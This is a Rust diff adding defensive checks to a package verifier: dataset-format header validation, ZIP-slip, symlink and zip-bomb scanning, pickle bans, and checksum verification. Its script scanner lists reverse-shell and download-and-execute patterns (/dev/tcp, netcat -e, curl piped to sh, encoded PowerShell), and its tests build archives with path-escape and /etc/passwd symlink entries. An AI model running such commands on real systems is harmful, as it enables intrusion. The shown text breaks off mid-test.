@@ -1076,7 +1076,192 @@ pub fn inspect_header_and_bounds(path: &Path) -> Result<(String, bool, Option<St
         return Ok(("safetensors".into(), true, None, vec![]));
     }
 
-    // 3. Archives & executables
+    // 3. Dataset format header & structure sanity checks
+    if name_lower.ends_with(".parquet") {
+        use std::io::{Seek, SeekFrom};
+        if file_len < 12 {
+            return Ok((
+                "parquet".into(),
+                false,
+                Some("Parquet file shorter than 12-byte PAR1 header + footer".into()),
+                vec![],
+            ));
+        }
+        if slice.len() < 4 || &slice[0..4] != b"PAR1" {
+            return Ok((
+                "parquet".into(),
+                false,
+                Some("Parquet file missing PAR1 header magic".into()),
+                vec![],
+            ));
+        }
+        let mut f2 = open_nofollow(path)?;
+        f2.seek(SeekFrom::Start(file_len - 8))?;
+        let mut tail = [0u8; 8];
+        f2.read_exact(&mut tail)?;
+        if &tail[4..8] != b"PAR1" {
+            return Ok((
+                "parquet".into(),
+                false,
+                Some("Parquet file missing PAR1 footer magic".into()),
+                vec![],
+            ));
+        }
+        let footer_meta_len = u32::from_le_bytes([tail[0], tail[1], tail[2], tail[3]]) as u64;
+        if footer_meta_len > file_len - 12 {
+            return Ok((
+                "parquet".into(),
+                false,
+                Some(format!(
+                    "Parquet footer metadata length {footer_meta_len} exceeds file payload bounds ({file_len} bytes)"
+                )),
+                vec![],
+            ));
+        }
+        return Ok(("parquet".into(), true, None, vec![]));
+    }
+
+    if name_lower.ends_with(".arrow")
+        || name_lower.ends_with(".ipc")
+        || name_lower.ends_with(".feather")
+    {
+        use std::io::{Seek, SeekFrom};
+        if file_len >= 12 && slice.len() >= 6 && &slice[0..6] == b"ARROW1" {
+            let mut f2 = open_nofollow(path)?;
+            f2.seek(SeekFrom::Start(file_len - 6))?;
+            let mut tail = [0u8; 6];
+            f2.read_exact(&mut tail)?;
+            if &tail != b"ARROW1" {
+                return Ok((
+                    "arrow".into(),
+                    false,
+                    Some("Arrow IPC file missing trailing ARROW1 footer magic".into()),
+                    vec![],
+                ));
+            }
+            return Ok(("arrow".into(), true, None, vec![]));
+        }
+        if slice.len() >= 4 && slice[0..4] == [0xff, 0xff, 0xff, 0xff] {
+            return Ok(("arrow".into(), true, None, vec![]));
+        }
+        if name_lower.ends_with(".feather")
+            && file_len >= 8
+            && slice.len() >= 4
+            && &slice[0..4] == b"FEA1"
+        {
+            let mut f2 = open_nofollow(path)?;
+            f2.seek(SeekFrom::Start(file_len - 4))?;
+            let mut tail = [0u8; 4];
+            f2.read_exact(&mut tail)?;
+            if &tail == b"FEA1" {
+                return Ok(("arrow".into(), true, None, vec![]));
+            }
+        }
+        return Ok((
+            "arrow".into(),
+            false,
+            Some("Arrow/IPC/Feather file missing valid ARROW1 header or IPC stream continuation marker".into()),
+            vec![],
+        ));
+    }
+
+    if name_lower.ends_with(".jsonl") || name_lower.ends_with(".ndjson") {
+        const JSONL_SAMPLE_BYTES: usize = 256 * 1024;
+        let f2 = open_nofollow(path)?;
+        let mut buf = Vec::new();
+        f2.take(JSONL_SAMPLE_BYTES as u64).read_to_end(&mut buf)?;
+        if buf.contains(&0) {
+            return Ok((
+                "jsonl".into(),
+                false,
+                Some("JSONL/NDJSON file contains NUL bytes (possible binary smuggling)".into()),
+                vec![],
+            ));
+        }
+        let truncated = file_len > buf.len() as u64;
+        let text = match decode_utf8_prefix(&buf, truncated) {
+            Ok(s) => s,
+            Err(e) => {
+                return Ok((
+                    "jsonl".into(),
+                    false,
+                    Some(format!("JSONL/NDJSON file is not valid UTF-8: {e}")),
+                    vec![],
+                ));
+            }
+        };
+        let check_slice = if truncated {
+            match text.rfind('\n') {
+                Some(idx) => &text[..idx],
+                None => {
+                    let trimmed = text.trim_start();
+                    if trimmed.is_empty()
+                        || matches!(
+                            trimmed.as_bytes()[0],
+                            b'{' | b'[' | b'"' | b'-' | b'0'..=b'9' | b't' | b'f' | b'n'
+                        )
+                    {
+                        return Ok(("jsonl".into(), true, None, vec![]));
+                    }
+                    return Ok((
+                        "jsonl".into(),
+                        false,
+                        Some("JSONL/NDJSON line 1 does not start with valid JSON".into()),
+                        vec![],
+                    ));
+                }
+            }
+        } else {
+            text
+        };
+        let mut checked = 0usize;
+        for (idx, raw_line) in check_slice.lines().enumerate() {
+            let line = raw_line.trim();
+            if line.is_empty() {
+                continue;
+            }
+            if let Err(e) = serde_json::from_str::<serde_json::Value>(line) {
+                return Ok((
+                    "jsonl".into(),
+                    false,
+                    Some(format!("JSONL/NDJSON line {} is not valid JSON: {e}", idx + 1)),
+                    vec![],
+                ));
+            }
+            checked += 1;
+            if checked >= 20 {
+                break;
+            }
+        }
+        return Ok(("jsonl".into(), true, None, vec![]));
+    }
+
+    if name_lower.ends_with(".csv") || name_lower.ends_with(".tsv") {
+        const CSV_SAMPLE_BYTES: usize = 64 * 1024;
+        let f2 = open_nofollow(path)?;
+        let mut buf = Vec::new();
+        f2.take(CSV_SAMPLE_BYTES as u64).read_to_end(&mut buf)?;
+        if buf.contains(&0) {
+            return Ok((
+                "csv".into(),
+                false,
+                Some("CSV/TSV file contains NUL bytes (possible binary smuggling)".into()),
+                vec![],
+            ));
+        }
+        let truncated = file_len > buf.len() as u64;
+        if let Err(e) = decode_utf8_prefix(&buf, truncated) {
+            return Ok((
+                "csv".into(),
+                false,
+                Some(format!("CSV/TSV file is not valid UTF-8: {e}")),
+                vec![],
+            ));
+        }
+        return Ok(("csv".into(), true, None, vec![]));
+    }
+
+    // 4. Archives & executables
     if slice.len() >= 4 && &slice[0..4] == b"\x7fELF" {
         return Ok(("elf".into(), true, None, vec![]));
     }
@@ -1091,6 +1276,16 @@ pub fn inspect_header_and_bounds(path: &Path) -> Result<(String, bool, Option<St
     }
 
     Ok(("binary".into(), true, None, vec![]))
+}
+
+/// Decodes a UTF-8 byte buffer, trimming an incomplete trailing multi-byte UTF-8 sequence
+/// when truncated is true (e.g. a 64 KB or 256 KB sample prefix of a larger file).
+fn decode_utf8_prefix(buf: &[u8], truncated: bool) -> std::result::Result<&str, std::str::Utf8Error> {
+    match std::str::from_utf8(buf) {
+        Ok(s) => Ok(s),
+        Err(e) if truncated && e.error_len().is_none() => std::str::from_utf8(&buf[..e.valid_up_to()]),
+        Err(e) => Err(e),
+    }
 }
 
 fn check_suspicious_file(rel: &Path, format: &str, asset_type: &str) -> Option<String> {
@@ -1277,9 +1472,17 @@ fn check_payload_hardening(
     }
 
     // Models/datasets are always non-binary packages; tools only when they are
-    // config-only or skill packages (normal tool source repos may ship binaries).
+    // config-only or skill packages (normal tool source repos may ship binaries,
+    // EXCEPT native executables disguised under doc/image/text/config extensions).
     let non_binary_pkg = !is_tool || kind.is_some();
     if !non_binary_pkg {
+        if DATA_OR_CONFIG_EXTS.contains(&ext.as_str())
+            && let Some(magic) = native_binary_magic(abs)?
+        {
+            return Ok(Some(format!(
+                "disguised {magic} native executable (magic bytes, named '.{ext}') inside tool package"
+            )));
+        }
         return Ok(None);
     }
     let pkg = kind.map(|k| k.label().to_string()).unwrap_or_else(|| format!("{asset_type} pack"));
@@ -1302,6 +1505,317 @@ fn check_payload_hardening(
         )));
     }
     Ok(None)
+}
+
+const TOOL_SCRIPT_EXTS: &[&str] = &["sh", "bash", "zsh", "py", "ps1", "bat", "cmd"];
+const TOOL_CHECKSUM_FILES: &[&str] = &["sha256sums", "checksums.txt", "sha256sums.txt"];
+
+/// Scans a ZIP archive for zip-slip (../ or absolute paths), Unix symlink entries,
+/// zip-bomb expansion ratios, and (for datasets) hidden scripts/executables/pickles.
+fn scan_zip_archive(path: &Path, asset_type: &str) -> Result<Option<String>> {
+    const ENTRY_BOMB_MIN_BYTES: u64 = 100 * 1024 * 1024;
+    const ENTRY_BOMB_MAX_RATIO: u64 = 100;
+    const TOTAL_BOMB_MIN_BYTES: u64 = 512 * 1024 * 1024;
+    const TOTAL_BOMB_MAX_RATIO: u64 = 50;
+
+    let is_dataset = asset_type.eq_ignore_ascii_case("dataset");
+    let file = open_nofollow(path)?;
+    let compressed_archive_len = file.metadata()?.len();
+    let mut archive = match zip::ZipArchive::new(file) {
+        Ok(a) => a,
+        Err(e) => {
+            if ext_lower(path) == "zip" {
+                return Ok(Some(format!("corrupt or unreadable ZIP archive: {e}")));
+            }
+            return Ok(None);
+        }
+    };
+
+    let mut total_uncompressed: u64 = 0;
+    for i in 0..archive.len() {
+        let entry = match archive.by_index(i) {
+            Ok(e) => e,
+            Err(e) => {
+                return Ok(Some(format!("corrupt ZIP entry at index {i}: {e}")));
+            }
+        };
+        let raw_name = entry.name().to_string();
+        if !(entry.is_dir() && (raw_name == "./" || raw_name == ".")) {
+            let trimmed = raw_name.trim_end_matches('/');
+            if trimmed.is_empty() || raw_name.starts_with('/') || raw_name.contains('\\') {
+                return Ok(Some(format!(
+                    "unsafe ZIP entry path '{raw_name}': absolute or backslash path is forbidden"
+                )));
+            }
+            if let Err(e) = validate_relative_path(Path::new(trimmed)) {
+                return Ok(Some(format!("unsafe ZIP entry path '{raw_name}': {e}")));
+            }
+        }
+
+        if entry.is_symlink()
+            || entry.unix_mode().is_some_and(|mode| (mode >> 12) == 0o12)
+        {
+            return Ok(Some(format!(
+                "forbidden symlink entry '{raw_name}' inside ZIP archive"
+            )));
+        }
+
+        let uncomp = entry.size();
+        let comp = entry.compressed_size();
+        total_uncompressed = total_uncompressed.saturating_add(uncomp);
+        if uncomp > ENTRY_BOMB_MIN_BYTES && (comp == 0 || uncomp / comp > ENTRY_BOMB_MAX_RATIO) {
+            return Ok(Some(format!(
+                "suspected ZIP bomb entry '{raw_name}' (uncompressed {uncomp} bytes vs compressed {comp} bytes)"
+            )));
+        }
+
+        if is_dataset && !entry.is_dir() {
+            let inner_ext = ext_lower(Path::new(&raw_name));
+            if matches!(inner_ext.as_str(), "pkl" | "pickle") {
+                return Ok(Some(format!(
+                    "forbidden pickle entry '{raw_name}' inside dataset ZIP archive"
+                )));
+            }
+            if SUSPICIOUS_SCRIPT_EXTS.contains(&inner_ext.as_str())
+                || NATIVE_BINARY_EXTS.contains(&inner_ext.as_str())
+            {
+                return Ok(Some(format!(
+                    "forbidden executable or script entry '{raw_name}' inside dataset ZIP archive"
+                )));
+            }
+        }
+    }
+
+    if total_uncompressed > TOTAL_BOMB_MIN_BYTES
+        && (compressed_archive_len == 0
+            || total_uncompressed / compressed_archive_len > TOTAL_BOMB_MAX_RATIO)
+    {
+        return Ok(Some(format!(
+            "suspected ZIP bomb archive (total uncompressed {total_uncompressed} bytes vs archive {compressed_archive_len} bytes)"
+        )));
+    }
+
+    Ok(None)
+}
+
+fn pipe_targets_shell(after_pipe: &str) -> bool {
+    let mut rest = after_pipe.trim_start();
+    if let Some(stripped) = rest.strip_prefix("sudo")
+        && stripped.starts_with(char::is_whitespace)
+    {
+        rest = stripped.trim_start();
+    }
+    let token = rest.split_whitespace().next().unwrap_or("");
+    let base = token.rsplit('/').next().unwrap_or(token);
+    matches!(
+        base,
+        "sh" | "bash" | "zsh" | "dash" | "ksh" | "python" | "python3" | "eval"
+    )
+}
+
+/// Scans a command or script text for high-signal drop-and-exec / reverse-shell patterns.
+fn scan_critical_script_pattern(text: &str, is_ps1: bool) -> Option<&'static str> {
+    for raw_line in text.lines() {
+        let trimmed = raw_line.trim();
+        if trimmed.is_empty()
+            || (trimmed.starts_with('#') && !trimmed.starts_with("#!"))
+            || trimmed.starts_with("//")
+        {
+            continue;
+        }
+        let lower = trimmed.to_ascii_lowercase();
+        if lower.starts_with("rem ") {
+            continue;
+        }
+
+        if lower.contains("/dev/tcp/") {
+            return Some("/dev/tcp/ reverse shell");
+        }
+        if lower.contains("nc -e ") || lower.contains("ncat -e ") || lower.contains("netcat -e ") {
+            return Some("netcat -e reverse shell");
+        }
+        if (lower.contains("python ") || lower.contains("python3 "))
+            && lower.contains("-c")
+            && lower.contains("socket")
+            && lower.contains("subprocess")
+        {
+            return Some("python socket+subprocess reverse shell");
+        }
+        if (lower.contains("powershell") || lower.contains("pwsh"))
+            && (lower.contains(" -enc ")
+                || lower.contains(" -encodedcommand")
+                || lower.contains("iex(")
+                || lower.contains("iex ")
+                || lower.contains("invoke-expression"))
+        {
+            return Some("obfuscated PowerShell execution");
+        }
+        if is_ps1
+            && (lower.contains("iex(") || lower.contains("invoke-expression"))
+            && (lower.contains("downloadstring")
+                || lower.contains("webclient")
+                || lower.contains("frombase64string"))
+        {
+            return Some("PowerShell download-and-execute");
+        }
+
+        for (idx, _) in lower.match_indices('|') {
+            if lower.as_bytes().get(idx + 1) == Some(&b'|')
+                || (idx > 0 && lower.as_bytes().get(idx - 1) == Some(&b'|'))
+            {
+                continue;
+            }
+            let before = &lower[..idx];
+            let after = &lower[idx + 1..];
+            if !pipe_targets_shell(after) {
+                continue;
+            }
+            if before.contains("curl ") || before.starts_with("curl\t") {
+                return Some("curl piped to shell");
+            }
+            if before.contains("wget ") || before.starts_with("wget\t") {
+                return Some("wget piped to shell");
+            }
+            if before.contains("base64")
+                && (before.contains(" -d") || before.contains("--decode"))
+            {
+                return Some("base64-decoded payload piped to shell");
+            }
+        }
+    }
+    None
+}
+
+/// Scans tool package package.json lifecycle hooks and shell/Python/PowerShell scripts
+/// for high-signal drop-and-exec patterns. Returns (critical_error, warnings).
+fn scan_tool_scripts_and_hooks(
+    abs: &Path,
+    rel: &Path,
+    format: &str,
+) -> Result<(Option<String>, Vec<String>)> {
+    const MAX_SCRIPT_SCAN_BYTES: u64 = 1024 * 1024;
+    let name = file_name_lower(rel);
+    let ext = ext_lower(rel);
+    let mut warnings = Vec::new();
+
+    if name == "package.json" {
+        let f = open_nofollow(abs)?;
+        let mut buf = Vec::new();
+        f.take(MAX_SCRIPT_SCAN_BYTES).read_to_end(&mut buf)?;
+        let text = String::from_utf8_lossy(&buf);
+        if let Ok(v) = serde_json::from_str::<serde_json::Value>(&text)
+            && let Some(scripts) = v.get("scripts").and_then(|s| s.as_object())
+        {
+            for hook in ["preinstall", "install", "postinstall", "prepare"] {
+                if let Some(cmd) = scripts.get(hook).and_then(|c| c.as_str()) {
+                    let trimmed = cmd.trim();
+                    if trimmed.is_empty() {
+                        continue;
+                    }
+                    if let Some(pat) = scan_critical_script_pattern(trimmed, false) {
+                        return Ok((
+                            Some(format!(
+                                "critical drop-and-exec pattern ({pat}) in package.json '{hook}' hook"
+                            )),
+                            warnings,
+                        ));
+                    }
+                    let preview: String = trimmed.chars().take(120).collect();
+                    warnings.push(format!(
+                        "package.json declares '{hook}' lifecycle hook: {preview}"
+                    ));
+                }
+            }
+        }
+        return Ok((None, warnings));
+    }
+
+    let is_script = TOOL_SCRIPT_EXTS.contains(&ext.as_str())
+        || matches!(name.as_str(), "makefile" | "setup.py")
+        || format == "script";
+    if is_script {
+        let f = open_nofollow(abs)?;
+        let mut buf = Vec::new();
+        f.take(MAX_SCRIPT_SCAN_BYTES).read_to_end(&mut buf)?;
+        let text = String::from_utf8_lossy(&buf);
+        if let Some(pat) = scan_critical_script_pattern(&text, ext == "ps1") {
+            return Ok((
+                Some(format!(
+                    "high-risk drop-and-exec/obfuscated script pattern detected ({pat})"
+                )),
+                warnings,
+            ));
+        }
+    }
+
+    Ok((None, warnings))
+}
+
+fn normalize_rel_key(p: &Path) -> String {
+    p.to_string_lossy()
+        .replace('\\', "/")
+        .trim_start_matches("./")
+        .to_string()
+}
+
+/// Parses a standard SHA256SUMS / checksums.txt file and verifies every listed file
+/// that exists in computed_hashes. Returns a list of (listed_file, error_message) mismatches.
+fn verify_bundled_checksum_file(
+    abs: &Path,
+    rel: &Path,
+    computed_hashes: &HashMap<String, String>,
+) -> Result<Vec<(String, String)>> {
+    const MAX_SUMS_BYTES: u64 = 1024 * 1024;
+    let f = open_nofollow(abs)?;
+    let mut buf = Vec::new();
+    f.take(MAX_SUMS_BYTES).read_to_end(&mut buf)?;
+    let text = String::from_utf8_lossy(&buf);
+    let parent = rel.parent();
+    let mut mismatches = Vec::new();
+
+    for raw_line in text.lines() {
+        let line = raw_line.trim();
+        if line.is_empty() || line.starts_with('#') {
+            continue;
+        }
+        let mut parts = line.splitn(2, char::is_whitespace);
+        let Some(hash_str) = parts.next() else {
+            continue;
+        };
+        let Some(rest) = parts.next() else {
+            continue;
+        };
+        if hash_str.len() != 64 || !hash_str.bytes().all(|b| b.is_ascii_hexdigit()) {
+            continue;
+        }
+        let listed = rest.trim_start().trim_start_matches('*').trim_start_matches("./");
+        if listed.is_empty() {
+            continue;
+        }
+        let candidate = match parent {
+            Some(dir) if !dir.as_os_str().is_empty() => normalize_rel_key(&dir.join(listed)),
+            _ => listed.replace('\\', "/"),
+        };
+        let actual_opt = computed_hashes
+            .get(&candidate)
+            .or_else(|| computed_hashes.get(listed));
+        if let Some(actual) = actual_opt
+            && !actual.eq_ignore_ascii_case(hash_str)
+        {
+            mismatches.push((
+                candidate.clone(),
+                format!(
+                    "bundled checksum mismatch in '{}' for '{}': expected {}, got {}",
+                    rel.display(),
+                    candidate,
+                    hash_str,
+                    actual
+                ),
+            ));
+        }
+    }
+
+    Ok(mismatches)
 }
 
 fn collect_files(root: &Path, base: &Path, out: &mut Vec<(PathBuf, PathBuf)>) -> Result<()> {
@@ -1435,10 +1949,18 @@ pub fn verify_path_for_transfer(
     let mut header_ok_all = true;
     let mut script_ok = true;
     let pkg_kind = detect_config_or_skill_package(&pairs);
+    let is_dataset = asset_type.eq_ignore_ascii_case("dataset");
+    let is_tool = asset_type.eq_ignore_ascii_case("tool");
+    let mut computed_hashes: HashMap<String, String> = HashMap::new();
+    let mut checksum_manifests: Vec<(PathBuf, PathBuf)> = Vec::new();
 
     for (abs, rel) in pairs {
         let rel_str = rel.to_string_lossy().to_string();
         let (sha256, size_bytes) = sha256_file(&abs)?;
+        computed_hashes.insert(normalize_rel_key(&rel), sha256.clone());
+        if is_tool && TOOL_CHECKSUM_FILES.contains(&file_name_lower(&rel).as_str()) {
+            checksum_manifests.push((abs.clone(), rel.clone()));
+        }
 
         // Check 1: SHA-256 verification
         if let Some(map) = expected_sha256
@@ -1474,6 +1996,18 @@ pub fn verify_path_for_transfer(
                     danger_msg,
                 ));
             }
+        } else if has_pickle && is_dataset {
+            pickle_ok = false;
+            let msg = "pickle payload (.pkl/.pickle) is forbidden in dataset bundles — use safe data formats (Parquet, Arrow, JSONL, CSV)".to_string();
+            errors.push(format!("{rel_str}: {msg}"));
+            if first_failure.is_none() {
+                first_failure = Some((
+                    rel_str.clone(),
+                    "pickle_code_exec_scan".into(),
+                    "critical".into(),
+                    msg,
+                ));
+            }
         } else if has_pickle {
             f_warnings.push(
                 "Pickle-serialized checkpoint present; prefer SafeTensors or GGUF when available"
@@ -1481,27 +2015,28 @@ pub fn verify_path_for_transfer(
             );
         }
 
-        // Check 3: GGUF / SafeTensors header + payload bounds
+        // Check 3: GGUF / SafeTensors / dataset format header + payload bounds
         let (format, header_ok, header_err, hdr_warns) = inspect_header_and_bounds(&abs)?;
         f_warnings.extend(hdr_warns);
-        if let Some(herr) = header_err {
-            header_ok_all = false;
-            errors.push(format!("{rel_str}: {herr}"));
-            if first_failure.is_none() {
-                first_failure = Some((
-                    rel_str.clone(),
-                    "header_payload_integrity".into(),
-                    "critical".into(),
-                    herr,
-                ));
-            }
-        }
 
-        // Check 4: Suspicious executables/scripts in weight/dataset packs
-        let suspicious = match check_suspicious_file(&rel, &format, asset_type) {
+        // Check 4: Suspicious executables/scripts, ZIP archive safety, and tool install-hook/script red flags
+        // Evaluated before recording header_err as first_failure so disguised native binaries
+        // (e.g. Mach-O/ELF/PE named .csv or .parquet) surface as disguised executables first.
+        let mut suspicious = match check_suspicious_file(&rel, &format, asset_type) {
             Some(e) => Some(e),
             None => check_payload_hardening(&abs, &rel, asset_type, pkg_kind)?,
         };
+        if suspicious.is_none()
+            && (is_dataset || is_tool)
+            && (format == "zip" || ext_lower(&rel) == "zip")
+        {
+            suspicious = scan_zip_archive(&abs, asset_type)?;
+        }
+        if suspicious.is_none() && is_tool {
+            let (tool_err, tool_warns) = scan_tool_scripts_and_hooks(&abs, &rel, &format)?;
+            f_warnings.extend(tool_warns);
+            suspicious = tool_err;
+        }
         if let Some(script_err) = suspicious {
             script_ok = false;
             errors.push(format!("{rel_str}: {script_err}"));
@@ -1511,6 +2046,18 @@ pub fn verify_path_for_transfer(
                     "suspicious_file_script_scan".into(),
                     "critical".into(),
                     script_err,
+                ));
+            }
+        }
+        if let Some(herr) = header_err {
+            header_ok_all = false;
+            errors.push(format!("{rel_str}: {herr}"));
+            if first_failure.is_none() {
+                first_failure = Some((
+                    rel_str.clone(),
+                    "header_payload_integrity".into(),
+                    "critical".into(),
+                    herr,
                 ));
             }
         }
@@ -1525,6 +2072,24 @@ pub fn verify_path_for_transfer(
             has_pickle,
             warnings: f_warnings,
         });
+    }
+
+    // Tool bundled checksum manifest verification (SHA256SUMS / checksums.txt / sha256sums.txt)
+    for (manifest_abs, manifest_rel) in checksum_manifests {
+        for (target_rel, msg) in
+            verify_bundled_checksum_file(&manifest_abs, &manifest_rel, &computed_hashes)?
+        {
+            sha_ok = false;
+            errors.push(msg.clone());
+            if first_failure.is_none() {
+                first_failure = Some((
+                    target_rel,
+                    "sha256_integrity".into(),
+                    "critical".into(),
+                    msg,
+                ));
+            }
+        }
     }
 
     let passed = errors.is_empty();
@@ -1561,7 +2126,7 @@ pub fn verify_path_for_transfer(
             severity: if header_ok_all { "info" } else { "critical" }.into(),
             failing_file: None,
             reason: if header_ok_all {
-                "GGUF/SafeTensors headers and tensor byte offsets verified".into()
+                "GGUF/SafeTensors and dataset format headers verified".into()
             } else {
                 "Malformed header or out-of-bounds tensor offsets detected".into()
             },
@@ -2000,7 +2565,7 @@ mod tests {
 
         // Legit dataset.
         let dir = tempdir().unwrap();
-        write_tree(dir.path(), &[("train.parquet", b"PAR1data"), ("data.jsonl", b"{}\n"), ("data.csv", b"a,b\n1,2\n")]);
+        write_tree(dir.path(), &[("train.parquet", &valid_parquet_bytes()), ("data.jsonl", b"{}\n"), ("data.csv", b"a,b\n1,2\n")]);
         let rep = verify_path(dir.path(), "dataset", None, None).unwrap();
         assert!(rep.passed, "{:?}", rep.errors);
 
@@ -2044,4 +2609,262 @@ mod tests {
         assert!(checked > 0);
     }
 
+
+    fn build_zip_bytes(entries: &[(&str, &[u8], Option<u32>)]) -> Vec<u8> {
+        use std::io::Write;
+        let mut cursor = std::io::Cursor::new(Vec::new());
+        {
+            let mut zw = zip::ZipWriter::new(&mut cursor);
+            for (name, data, mode) in entries {
+                let mut opts = zip::write::SimpleFileOptions::default()
+                    .compression_method(zip::CompressionMethod::Stored);
+                if let Some(m) = mode {
+                    opts = opts.unix_permissions(*m);
+                }
+                zw.start_file(*name, opts).unwrap();
+                zw.write_all(data).unwrap();
+            }
+            zw.finish().unwrap();
+        }
+        cursor.into_inner()
+    }
+
+    fn build_zip_symlink_bytes(name: &str, target: &str) -> Vec<u8> {
+        let mut cursor = std::io::Cursor::new(Vec::new());
+        {
+            let mut zw = zip::ZipWriter::new(&mut cursor);
+            let opts = zip::write::SimpleFileOptions::default()
+                .compression_method(zip::CompressionMethod::Stored);
+            zw.add_symlink(name, target, opts).unwrap();
+            zw.finish().unwrap();
+        }
+        cursor.into_inner()
+    }
+
+    fn valid_parquet_bytes() -> Vec<u8> {
+        let mut b = Vec::new();
+        b.extend_from_slice(b"PAR1");
+        b.extend_from_slice(b"rowgroupdata");
+        b.extend_from_slice(&(4u32).to_le_bytes());
+        b.extend_from_slice(b"PAR1");
+        b
+    }
+
+    #[test]
+    fn dataset_blocks_top_level_and_zip_pickle() {
+        let benign_pkl = b"\x80\x04}\x94.";
+        let d1 = tempfile::tempdir().unwrap();
+        write_tree(d1.path(), &[("train.pkl", benign_pkl)]);
+        let r1 = verify_path_for_transfer(d1.path(), "dataset", None, "tx-ds-pkl1").unwrap();
+        assert!(!r1.passed, "top-level .pkl in dataset must be quarantined");
+        assert_eq!(r1.quarantine_report.as_ref().unwrap().check_name, "pickle_code_exec_scan");
+
+        let d2 = tempfile::tempdir().unwrap();
+        let zbytes = build_zip_bytes(&[("split/data.pkl", benign_pkl, None)]);
+        write_tree(d2.path(), &[("bundle.zip", &zbytes)]);
+        let r2 = verify_path_for_transfer(d2.path(), "dataset", None, "tx-ds-pkl2").unwrap();
+        assert!(!r2.passed, ".pkl inside dataset .zip must be quarantined");
+        assert_eq!(r2.quarantine_report.as_ref().unwrap().check_name, "pickle_code_exec_scan");
+    }
+
+    #[test]
+    fn dataset_zip_archive_safety_blocks_zipslip_symlink_and_hidden_scripts() {
+        let d_slip = tempfile::tempdir().unwrap();
+        let z_slip = build_zip_bytes(&[("../escape.csv", b"a,b\n1,2\n", None)]);
+        write_tree(d_slip.path(), &[("slip.zip", &z_slip)]);
+        let r_slip = verify_path_for_transfer(d_slip.path(), "dataset", None, "tx-ds-slip").unwrap();
+        assert!(!r_slip.passed);
+        assert!(quarantine_reason(&r_slip).contains("unsafe ZIP entry path"));
+
+        let d_sym = tempfile::tempdir().unwrap();
+        let z_sym = build_zip_symlink_bytes("link.csv", "/etc/passwd");
+        write_tree(d_sym.path(), &[("sym.zip", &z_sym)]);
+        let r_sym = verify_path_for_transfer(d_sym.path(), "dataset", None, "tx-ds-sym").unwrap();
+        assert!(!r_sym.passed);
+        assert!(quarantine_reason(&r_sym).contains("symlink"));
+
+        let d_sh = tempfile::tempdir().unwrap();
+        let z_sh = build_zip_bytes(&[("scripts/run.sh", b"#!/bin/sh\necho hi\n", None)]);
+        write_tree(d_sh.path(), &[("hidden_sh.zip", &z_sh)]);
+        let r_sh = verify_path_for_transfer(d_sh.path(), "dataset", None, "tx-ds-sh").unwrap();
+        assert!(!r_sh.passed);
+        assert!(quarantine_reason(&r_sh).contains("forbidden executable or script"));
+
+        let d_exe = tempfile::tempdir().unwrap();
+        let z_exe = build_zip_bytes(&[("bin/dropper.exe", &pe_bytes(), None)]);
+        write_tree(d_exe.path(), &[("hidden_exe.zip", &z_exe)]);
+        let r_exe = verify_path_for_transfer(d_exe.path(), "dataset", None, "tx-ds-exe").unwrap();
+        assert!(!r_exe.passed);
+
+        let d_ok = tempfile::tempdir().unwrap();
+        let z_ok = build_zip_bytes(&[("train.csv", b"id,text\n1,hello\n", None)]);
+        write_tree(d_ok.path(), &[("clean.zip", &z_ok)]);
+        let r_ok = verify_path_for_transfer(d_ok.path(), "dataset", None, "tx-ds-ok").unwrap();
+        assert!(r_ok.passed, "clean dataset zip should pass: {:?}", r_ok.errors);
+    }
+
+    #[test]
+    fn dataset_format_sanity_parquet_arrow_jsonl_csv() {
+        let d_ok = tempfile::tempdir().unwrap();
+        let mut arrow_file = Vec::new();
+        arrow_file.extend_from_slice(b"ARROW1");
+        arrow_file.extend_from_slice(b"payload");
+        arrow_file.extend_from_slice(b"ARROW1");
+        let arrow_stream = [0xffu8, 0xff, 0xff, 0xff, 0x00, 0x00, 0x00, 0x00];
+        let mut big_csv = String::from("id,val\n");
+        while big_csv.len() < 65534 {
+            big_csv.push_str("1,hello\n");
+        }
+        big_csv.push_str("2,\u{1F680}rocket\n");
+        write_tree(
+            d_ok.path(),
+            &[
+                ("data.parquet", &valid_parquet_bytes()),
+                ("table.arrow", &arrow_file),
+                ("stream.ipc", &arrow_stream),
+                ("samples.jsonl", b"{\"id\":1,\"text\":\"ok\"}\n{\"id\":2}\n"),
+                ("big.csv", big_csv.as_bytes()),
+            ],
+        );
+        let r_ok = verify_path_for_transfer(d_ok.path(), "dataset", None, "tx-ds-fmt-ok").unwrap();
+        assert!(r_ok.passed, "valid dataset formats should pass: {:?}", r_ok.errors);
+
+        let d_pq = tempfile::tempdir().unwrap();
+        write_tree(d_pq.path(), &[("bad.parquet", b"PAR1payload0000BAD!")]);
+        let r_pq = verify_path_for_transfer(d_pq.path(), "dataset", None, "tx-ds-pq").unwrap();
+        assert!(!r_pq.passed);
+        assert_eq!(r_pq.quarantine_report.as_ref().unwrap().check_name, "header_payload_integrity");
+
+        let d_ar = tempfile::tempdir().unwrap();
+        write_tree(d_ar.path(), &[("bad.arrow", b"NOTARROWDATA123456")]);
+        let r_ar = verify_path_for_transfer(d_ar.path(), "dataset", None, "tx-ds-ar").unwrap();
+        assert!(!r_ar.passed);
+        assert_eq!(r_ar.quarantine_report.as_ref().unwrap().check_name, "header_payload_integrity");
+
+        let d_jl = tempfile::tempdir().unwrap();
+        write_tree(d_jl.path(), &[("bad.jsonl", b"{\"ok\":1}\nnot-json-at-all\n")]);
+        let r_jl = verify_path_for_transfer(d_jl.path(), "dataset", None, "tx-ds-jl").unwrap();
+        assert!(!r_jl.passed);
+        assert_eq!(r_jl.quarantine_report.as_ref().unwrap().check_name, "header_payload_integrity");
+
+        let d_csv = tempfile::tempdir().unwrap();
+        write_tree(d_csv.path(), &[("bad.csv", b"col1,col2\nfoo,\x00bar\n")]);
+        let r_csv = verify_path_for_transfer(d_csv.path(), "dataset", None, "tx-ds-csv").unwrap();
+        assert!(!r_csv.passed);
+        assert_eq!(r_csv.quarantine_report.as_ref().unwrap().check_name, "header_payload_integrity");
+    }
+
+    #[test]
+    fn tool_zip_safety_and_disguised_native_binaries() {
+        let d_slip = tempfile::tempdir().unwrap();
+        let z_slip = build_zip_bytes(&[("../evil.sh", b"echo hi\n", None)]);
+        write_tree(d_slip.path(), &[("release.zip", &z_slip)]);
+        let r_slip = verify_path_for_transfer(d_slip.path(), "tool", None, "tx-tool-slip").unwrap();
+        assert!(!r_slip.passed);
+
+        let d_sym = tempfile::tempdir().unwrap();
+        let z_sym = build_zip_symlink_bytes("bin/link", "/bin/sh");
+        write_tree(d_sym.path(), &[("release.zip", &z_sym)]);
+        let r_sym = verify_path_for_transfer(d_sym.path(), "tool", None, "tx-tool-sym").unwrap();
